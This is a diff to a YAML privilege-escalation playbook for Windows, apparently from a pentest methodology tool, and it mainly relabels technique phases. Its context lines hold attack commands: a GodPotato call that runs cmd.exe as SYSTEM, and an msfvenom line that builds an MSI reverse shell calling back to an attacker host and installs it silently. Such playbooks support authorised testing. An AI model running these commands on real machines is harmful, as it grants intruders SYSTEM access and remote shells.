@@ -1,5 +1,6 @@
 id: windows-privesc
 title: Windows Local Privilege Escalation
+kind: service
 category: privesc
 description: Comprehensive methodology for escalating privileges on Windows machines. Covers SeImpersonate (Potato attacks), Unquoted Service Paths, Modifiable Services, and AlwaysInstallElevated MSI.
 triggers: {}
@@ -32,7 +33,7 @@ techniques:
       - tokens
   - id: win-godpotato-exploit
     title: Potato Exploit (SeImpersonatePrivilege -> SYSTEM)
-    phase: exploitation
+    phase: foothold
     purpose: Abuse DCOM / RPC impersonation to elevate from service account to NT AUTHORITY\SYSTEM.
     commands:
       - cmd: GodPotato-NET4.exe -cmd "cmd.exe /c whoami"
@@ -70,7 +71,7 @@ techniques:
       - services
   - id: win-always-install-elevated
     title: AlwaysInstallElevated Registry MSI Escalation
-    phase: exploitation
+    phase: foothold
     purpose: If AlwaysInstallElevated is set to 1 in both HKLM and HKCU, any low-privileged user can run an MSI installer with SYSTEM privileges.
     commands:
       - cmd: msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST|10.10.14.2}} LPORT=4444 -f msi -o setup.msi && msiexec /quiet /qn /i setup.msi
